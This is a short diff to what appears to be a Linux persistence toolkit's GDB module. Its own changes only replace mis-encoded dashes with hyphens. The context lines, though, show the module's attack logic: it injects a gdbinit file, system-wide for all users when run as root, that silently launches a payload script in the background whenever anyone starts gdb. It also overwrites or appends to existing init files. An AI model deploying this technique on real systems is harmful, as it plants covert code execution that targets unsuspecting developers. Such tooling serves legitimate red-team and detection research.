@@ -14,7 +14,7 @@ setup_gdb() {
 	# GDB's `shell` command executes arbitrary shell commands.
 	# GDB's `python` interface (if compiled in) can also execute code.
 	#
-	# This is developer-targeted persistence ΓÇö fires when anyone uses
+	# This is developer-targeted persistence - fires when anyone uses
 	# gdb for debugging on the system.
 	#
 	# Root:  /etc/gdb/gdbinit.d/ (system-wide, fires for ALL users)
@@ -212,14 +212,14 @@ shell ${payload_script} >/dev/null 2>&1 &
 	if [[ "$gdbinit_target" == *"/gdbinit.d/"* ]]; then
 		# Drop-in file
 		if [[ -f "$gdbinit_target" ]]; then
-			echo "[!] $gdbinit_target already exists ΓÇö overwriting."
+			echo "[!] $gdbinit_target already exists - overwriting."
 		fi
 		echo "$gdb_snippet" > "$gdbinit_target"
 		echo "[+] Created GDB init file: $gdbinit_target"
 	else
 		# Append to existing gdbinit
 		if grep -q "PANIX_GDB_START" "$gdbinit_target" 2>/dev/null; then
-			echo "[!] Already injected into $gdbinit_target ΓÇö skipping."
+			echo "[!] Already injected into $gdbinit_target - skipping."
 		else
 			if [[ -f "$gdbinit_target" ]]; then
 				cp -p "$gdbinit_target" "${gdbinit_target}.panix.bak"
